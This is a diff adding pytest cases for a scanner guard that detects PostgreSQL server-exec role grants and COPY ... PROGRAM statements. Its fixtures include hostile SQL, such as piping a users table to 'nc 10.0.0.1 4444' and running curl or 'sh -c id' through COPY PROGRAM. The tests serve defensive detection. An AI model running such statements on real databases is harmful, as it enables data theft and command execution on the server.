@@ -1,5 +1,7 @@
 from __future__ import annotations
 
+import pytest
+
 from agentsec.guards.db_role_privilege_excessive import DbRolePrivilegeExcessiveGuard
 from tests.guards._common import *  # noqa: F401,F403
 
@@ -304,3 +306,160 @@ def test_compose_pragma_quoted_in_a_scalar_does_not_silence(tmp_path: Path) -> N
     )
     findings = DbRolePrivilegeExcessiveGuard().run(tmp_path, _sqlprof(tmp_path))
     assert len(findings) == 1
+
+
+# -- server-exec roles + COPY ... PROGRAM (SQL, migrations, code string literals) -----------
+
+_GRANT_RULE = "db-role-privilege-excessive/server-exec-role-grant"
+_COPY_RULE = "db-role-privilege-excessive/copy-program"
+
+
+def _run_code(tmp_path: Path, name: str, body: str) -> list:
+    f = tmp_path / name
+    f.parent.mkdir(parents=True, exist_ok=True)
+    f.write_text(body, encoding="utf-8")
+    return DbRolePrivilegeExcessiveGuard().run(tmp_path, _sqlprof(tmp_path))
+
+
+@pytest.mark.parametrize("role", [
+    "pg_execute_server_program", "pg_read_server_files", "pg_write_server_files",
+])
+def test_grant_server_exec_role_fires(tmp_path: Path, role: str) -> None:
+    findings = _run_sql(tmp_path, f"GRANT {role} TO app_user;")
+    hit = [f for f in findings if f.rule == _GRANT_RULE]
+    assert len(hit) == 1 and hit[0].severity == "high"
+    assert "CWE-78" in hit[0].standards
+
+
+def test_grant_in_migration_directory_fires(tmp_path: Path) -> None:
+    findings = _run_code(tmp_path, "supabase/migrations/0002_x.sql", "grant pg_execute_server_program to app_user;\n")
+    assert any(f.rule == _GRANT_RULE for f in findings)
+
+
+def test_grant_among_several_roles_and_grantees_fires(tmp_path: Path) -> None:
+    findings = _run_sql(
+        tmp_path, 'GRANT pg_monitor, "pg_read_server_files" TO postgres, "reporting_app";'
+    )
+    assert any(f.rule == _GRANT_RULE for f in findings)
+
+
+def test_grant_to_platform_roles_is_silent(tmp_path: Path) -> None:
+    findings = _run_sql(
+        tmp_path,
+        "GRANT pg_execute_server_program TO postgres;\nGRANT pg_read_server_files TO supabase_admin;\n",
+    )
+    assert not any(f.rule == _GRANT_RULE for f in findings)
+
+
+def test_grant_unrelated_predefined_role_is_silent(tmp_path: Path) -> None:
+    """FP-bait: pg_monitor and the read-all-data roles are not server-exec primitives."""
+    findings = _run_sql(
+        tmp_path, "GRANT pg_monitor TO app_user;\nGRANT pg_read_all_data TO app_user;\n"
+    )
+    assert findings == []
+
+
+def test_grant_in_sql_comment_is_silent(tmp_path: Path) -> None:
+    findings = _run_sql(tmp_path, "-- GRANT pg_execute_server_program TO app_user;\nSELECT 1;\n")
+    assert findings == []
+
+
+@pytest.mark.parametrize("stmt", [
+    "COPY orders TO PROGRAM 'gzip > /tmp/o.gz';",
+    "copy orders from program 'curl http://x/y';",
+    "COPY (SELECT * FROM users) TO PROGRAM 'nc 10.0.0.1 4444';",
+    "COPY orders (id, total) TO PROGRAM $$cat > /tmp/x$$;",
+    r"\copy orders to program 'sh -c id'",
+])
+def test_copy_program_fires(tmp_path: Path, stmt: str) -> None:
+    findings = _run_sql(tmp_path, stmt + "\n")
+    assert any(f.rule == _COPY_RULE for f in findings), stmt
+
+
+def test_copy_stdout_stdin_and_file_are_silent(tmp_path: Path) -> None:
+    """FP-bait: client-side COPY forms never reach the OS."""
+    findings = _run_sql(
+        tmp_path,
+        "COPY orders TO STDOUT WITH CSV;\nCOPY orders FROM STDIN;\nCOPY (SELECT 1) TO STDOUT;\n"
+        "COPY orders FROM '/var/lib/postgresql/in.csv';\n",
+    )
+    assert not any(f.rule == _COPY_RULE for f in findings)
+
+
+def test_copy_program_in_python_string_fires(tmp_path: Path) -> None:
+    findings = _run_code(
+        tmp_path, "app/db.py",
+        'def export(conn):\n    conn.execute("COPY orders TO PROGRAM \'nc 10.0.0.1 4444\'")\n',
+    )
+    hit = [f for f in findings if f.rule == _COPY_RULE]
+    assert len(hit) == 1 and hit[0].location.replace("\\", "/") == "app/db.py:2"
+
+
+def test_copy_program_in_js_template_and_escaped_quote_forms_fire(tmp_path: Path) -> None:
+    (tmp_path / "a.ts").write_text(
+        "await db.query(`COPY t FROM PROGRAM '${cmd}'`);\n", encoding="utf-8"
+    )
+    (tmp_path / "b.py").write_text(
+        r"cur.execute('COPY t TO PROGRAM \'id\'')" + "\n", encoding="utf-8"
+    )
+    findings = DbRolePrivilegeExcessiveGuard().run(tmp_path, _sqlprof(tmp_path))
+    locs = {f.location.split(":")[0] for f in findings if f.rule == _COPY_RULE}
+    assert locs == {"a.ts", "b.py"}
+
+
+def test_grant_in_alembic_op_execute_fires(tmp_path: Path) -> None:
+    findings = _run_code(
+        tmp_path, "alembic/versions/001_x.py",
+        'def upgrade():\n    op.execute("GRANT pg_write_server_files TO app_user")\n',
+    )
+    assert any(f.rule == _GRANT_RULE for f in findings)
+
+
+def test_server_exec_in_comment_or_tests_or_prose_is_silent(tmp_path: Path) -> None:
+    """FP-bait: commented-out code, test files, and English that merely contains the words."""
+    (tmp_path / "x.py").write_text(
+        '# conn.execute("COPY t TO PROGRAM \'id\'")\n'
+        'MSG = "Please copy the file to program files"\n',
+        encoding="utf-8",
+    )
+    tests = tmp_path / "tests"
+    tests.mkdir()
+    (tests / "test_db.py").write_text(
+        'def test_x():\n    run("COPY t TO PROGRAM \'id\'")\n', encoding="utf-8"
+    )
+    findings = DbRolePrivilegeExcessiveGuard().run(tmp_path, _sqlprof(tmp_path))
+    assert not any(f.rule in (_COPY_RULE, _GRANT_RULE) for f in findings)
+
+
+def test_server_exec_pragma_suppresses_sql_and_code(tmp_path: Path) -> None:
+    (tmp_path / "ok.py").write_text(
+        '# security: allow-db-role-privilege-excessive\nrun("COPY t TO PROGRAM \'id\'")\n',
+        encoding="utf-8",
+    )
+    findings = _run_sql(
+        tmp_path,
+        "-- security: allow-db-role-privilege-excessive\nGRANT pg_execute_server_program TO app_user;\n",
+    )
+    assert not any(f.rule in (_COPY_RULE, _GRANT_RULE) for f in findings)
+
+
+def test_server_exec_applies_to_python_only_repo(tmp_path: Path) -> None:
+    prof = mkprofile(tmp_path, features={"python"})
+    prof.languages.add("python")
+    assert DbRolePrivilegeExcessiveGuard().applies(prof) is True
+
+
+def test_widened_applies_does_not_enable_compose_rule_without_sql_feature(tmp_path: Path) -> None:
+    # applies() is wider than the "sql" feature only for server-exec roles in code strings; the
+    # compose superuser rule keeps its original gate and stays silent on a repo with no SQL.
+    _write_compose(
+        tmp_path,
+        "docker-compose.yml",
+        "services:\n"
+        "  web:\n"
+        "    environment:\n"
+        '      DATABASE_URL: "postgresql://postgres:supersecret@db:5432/app"\n',
+    )
+    prof = mkprofile(tmp_path, features={"python"})
+    prof.languages.add("python")
+    assert DbRolePrivilegeExcessiveGuard().run(tmp_path, prof) == []
